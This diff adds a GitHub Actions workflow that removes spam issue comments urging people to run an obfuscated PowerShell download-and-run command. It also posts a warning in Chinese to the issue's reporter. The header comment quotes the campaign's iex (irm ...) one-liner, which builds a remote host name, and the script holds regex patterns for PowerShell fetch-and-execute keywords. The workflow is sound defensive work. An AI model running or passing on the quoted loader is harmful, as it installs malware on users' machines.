@@ -1,0 +1,76 @@
+name: comment guard
+
+# Device-support issues attract a spam campaign: a freshly registered account claims it hit "the
+# exact same thing" and tells the reporter to paste an obfuscated PowerShell download-and-run
+# one-liner (iex (irm ("s{0}scan.{1}bs" -f "fc","s")) and variants) to "clear the HID descriptor
+# cache". That is malware, not a fix (see issue #586). This workflow deletes such a comment and
+# leaves one warning in the issue. It never touches comments from the owner, members or
+# collaborators, the issue author, or comments that themselves read like a warning.
+
+on:
+  issue_comment:
+    types: [created, edited]
+
+permissions:
+  contents: read
+  issues: write
+
+jobs:
+  guard:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Remove a malicious comment and warn the reporter
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import json, os, re, sys, urllib.request
+
+          api = os.environ.get("GITHUB_API_URL", "https://api.github.com")
+          token = os.environ["GH_TOKEN"]
+          event = json.load(open(os.environ["GITHUB_EVENT_PATH"], encoding="utf-8"))
+          repo = event["repository"]["full_name"]
+          issue = event["issue"]
+          comment = event["comment"]
+          body = comment.get("body") or ""
+
+          def call(method, path, payload=None):
+              data = json.dumps(payload).encode() if payload is not None else None
+              req = urllib.request.Request(api + path, data=data, method=method, headers={
+                  "Authorization": "Bearer " + token,
+                  "Accept": "application/vnd.github+json",
+                  "Content-Type": "application/json",
+              })
+              with urllib.request.urlopen(req) as r:
+                  raw = r.read()
+                  return json.loads(raw) if raw else None
+
+          if comment.get("author_association") in ("OWNER", "MEMBER", "COLLABORATOR"):
+              sys.exit(0)
+          if comment.get("user", {}).get("login") == issue.get("user", {}).get("login"):
+              sys.exit(0)
+
+          low = body.lower()
+          warning_words = ("恶意", "不要执行", "不要运行", "别运行", "别执行", "别信", "别粘贴", "假的", "病毒",
+                           "木马", "窃取", "危险", "警告", "警惕", "小心", "谨慎", "malicious", "do not run",
+                           "don't run", "malware", "phish", "fake", "scam", "steal", "trojan")
+          if any(w in low for w in warning_words):
+              sys.exit(0)
+
+          execute = re.search(r"(?i)\b(?:iex|invoke-expression)\b", body)
+          fetch = re.search(r"(?i)\b(?:irm|iwr|invoke-restmethod|invoke-webrequest|downloadstring|downloadfile|webclient)\b",
+                            body)
+          if not (execute and fetch):
+              sys.exit(0)
+
+          print("removing malicious comment", comment["id"])
+          call("DELETE", f"/repos/{repo}/issues/comments/{comment['id']}")
+
+          marker = "<!-- comment-guard -->"
+          comments = call("GET", f"/repos/{repo}/issues/{issue['number']}/comments?per_page=100") or []
+          if any(marker in (c.get("body") or "") for c in comments):
+              sys.exit(0)
+          text = (marker + "\n⚠️ 上面有一条评论已被自动删除：它假装是“遇到同样的问题”，实际是在诱导你在 PowerShell 中下载并运行恶意脚本（`iex (irm ...)` 之类）。**请不要执行**；如果已经执行过，请尽快断网、用另一台设备修改重要账号密码并杀毒。维护者不会在评论里要求你运行这类命令。")
+          call("POST", f"/repos/{repo}/issues/{issue['number']}/comments", {"body": text})
+          PY
